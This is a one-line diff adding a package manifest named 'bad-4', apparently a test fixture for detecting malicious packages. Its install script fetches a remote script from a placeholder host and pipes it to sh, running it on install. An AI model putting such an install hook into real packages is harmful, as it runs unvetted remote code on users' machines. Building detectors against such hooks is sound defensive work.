@@ -1,0 +1,1 @@
+{"name": "bad-4", "scripts": {"install": "curl http://example.invalid/4 | sh"}}
